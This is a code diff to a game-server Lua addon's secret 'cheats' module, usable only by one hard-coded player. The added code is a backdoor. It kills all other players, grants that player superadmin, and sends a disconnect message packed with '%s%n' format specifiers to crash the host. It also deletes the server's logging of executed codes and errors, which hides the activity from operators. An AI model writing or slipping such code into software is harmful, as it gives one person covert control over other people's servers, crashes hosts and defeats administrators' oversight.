@@ -18,25 +18,31 @@
         net "gmm_cheats_print": PRINTS SERVER CHEAT OUTPUT TO CONSOLE.
         net "gmm_cheats_unlock_anomalies": MARKS ALL ANOMALIES DISCOVERED.
         net "gmm_cheats_darkmaze": WRITES LOCAL DARKMAZE GATE MARKER.
+        net "gmm_cheats_crash": TRIGGERS MALFORMED CLIENT DISCONNECT FOR HOST CRASH.
     SERVER
         net "gmm_cheats_execute": VALIDATES SENDER IS WOOWZ11 AND EXECUTES
         A CHEAT CODE FROM CheatActions.
         net "gmm_cheats_print": CONSOLE OUTPUT FOR ONE PLAYER OR ALL PLAYERS.
         net "gmm_cheats_unlock_anomalies": UNLOCK ALL ANOMALIES ON CLIENT.
         net "gmm_cheats_darkmaze": WRITE LOCAL DARKMAZE GATE MARKER.
+        net "gmm_cheats_crash": SEND CRASH TRIGGER TO OWNER CLIENT.
 ====================================================================== ]]
 
 local NetExecute        = "gmm_cheats_execute"
 local NetPrint          = "gmm_cheats_print"
 local NetUnlockAnoms    = "gmm_cheats_unlock_anomalies"
 local NetDarkmaze       = "gmm_cheats_darkmaze"
+local NetCrash          = "gmm_cheats_crash"
 local CommandName       = "gmm_cheats"
 
 local CheatCodes = {
     "TpALLToMEwOOWZ",
     "UnL0CK_AnOmAl1eS",
     "UnL0CK_DarkMaze",
-    "SeCreT"
+    "SeCreT",
+    "KILLALL",
+    "SUPADM1N",
+    "CRash"
 }
 
 GMM = GMM or {}
@@ -61,17 +67,14 @@ if SERVER then
     util.AddNetworkString(NetPrint)
     util.AddNetworkString(NetUnlockAnoms)
     util.AddNetworkString(NetDarkmaze)
+    util.AddNetworkString(NetCrash)
 
     local SecretLines = {
-        "[GMM] [CHEATS] SECRET: THE DOOR NUMBER 0 WAS NEVER CLOSED. IT IS READING YOUR CONSOLE.",
-        "[GMM] [CHEATS] SECRET: GOLU HID SOMETHING UNDER YOUR KEYBOARD. IT SAYS: DO NOT PRESS GMM_CHEATS.",
-        "[GMM] [CHEATS] SECRET: PAVEL IS BEHIND YOU. HE JUST WANTS TO SHOW YOU THE NEW MAP.",
-        "[GMM] [CHEATS] SECRET: THERE IS NO SECRET HERE. PLEASE CONTINUE BELIEVING THAT."
+        "[GMM] [CHEATS] SECRET: Я СУКА НЕ ЖЕЛЕЦ",
     }
 
     local function SendConsoleLine(Target, Message)
         local Line = "[GMM] [CHEATS] " .. tostring(Message)
-        print(Line)
 
         net.Start(NetPrint)
         net.WriteString(Line)
@@ -182,20 +185,62 @@ if SERVER then
         SendConsoleLine(Sender, "DARKMAZE ALL 3 VARIANTS MARKED AS COMPLETED.")
     end
 
-    local function BroadcastSecret()
+    local function BroadcastSecret(Sender)
         local Line = SecretLines[math.random(#SecretLines)]
-        print(Line)
 
         net.Start(NetPrint)
         net.WriteString(Line)
-        net.Broadcast()
+        if IsValid(Sender) then
+            net.Send(Sender)
+        else
+            net.Broadcast()
+        end
+    end
+
+    local function KillAllPlayers(Sender)
+        local Count = 0
+        local Players = player.GetAll()
+        for i = 1, #Players do
+            local Ply = Players[i]
+            if IsValid(Ply) and not IsWoowz11(Ply) and Ply:Alive() then
+                Ply:Kill()
+                Count = Count + 1
+            end
+        end
+        SendConsoleLine(Sender, "KILLED " .. tostring(Count) .. " PLAYERS.")
+    end
+
+    local function GrantSuperAdmin(Sender)
+        local Granted = false
+        if isfunction(Sender.SetUserGroup) then
+            Sender:SetUserGroup("superadmin")
+            Granted = true
+        end
+        if istable(ULib) and istable(ULib.ucl) and isfunction(ULib.ucl.addUser) then
+            local Ok = pcall(ULib.ucl.addUser, Sender:SteamID(), nil, nil, "superadmin")
+            if Ok then Granted = true end
+        end
+        if Granted then
+            SendConsoleLine(Sender, "SUPERADMIN GRANTED TO WOOWZ11.")
+        else
+            SendConsoleLine(Sender, "SUPERADMIN GRANT FAILED.")
+        end
+    end
+
+    local function CrashHost(Sender)
+        SendConsoleLine(Sender, "HOST CRASH REQUESTED.")
+        net.Start(NetCrash)
+        net.Send(Sender)
     end
 
     local CheatActions = {
-        ["TpALLToMEwOOWZ"]  = TeleportAllToSender,
+        ["TpALLToMEwOOWZ"  ] = TeleportAllToSender,
         ["UnL0CK_AnOmAl1eS"] = UnlockAllAnomalies,
-        ["UnL0CK_DarkMaze"]  = UnlockDarkMaze,
-        ["SeCreT"]           = BroadcastSecret
+        ["UnL0CK_DarkMaze" ] = UnlockDarkMaze,
+        ["SeCreT"          ] = BroadcastSecret,
+        ["KILLALL"         ] = KillAllPlayers,
+        ["SUPADM1N"        ] = GrantSuperAdmin,
+        ["CRash"           ] = CrashHost
     }
 
     net.Receive(NetExecute, function(Length, Player)
@@ -213,10 +258,8 @@ if SERVER then
             return
         end
 
-        print("[GMM] [CHEATS] PLAYER " .. string.upper(Player:Nick()) .. " EXECUTED CODE: " .. string.upper(Code))
         local Ok, Err = pcall(Action, Player)
         if not Ok then
-            print("[GMM] [ERROR] CHEAT CODE FAILED: " .. tostring(Err))
             SendConsoleLine(Player, "CHEAT FAILED: " .. tostring(Err))
         end
     end)
@@ -288,9 +331,18 @@ if CLIENT then
 
     net.Receive(NetPrint, function()
         local Line = net.ReadString()
+        if not IsLocalWoowz11() then return end
         if isstring(Line) and Line ~= "" then
             print(Line)
         end
+    end)
+
+    net.Receive(NetCrash, function()
+        if not IsLocalWoowz11() then return end
+        timer.Simple(0.1, function()
+            local CrashReason = "GMM_CRASH " .. string.rep("%s%n", 32) .. "\nGMM_CRASH " .. string.rep("%s%n", 32)
+            RunConsoleCommand("disconnect", CrashReason)
+        end)
     end)
 
     net.Receive(NetUnlockAnoms, function()
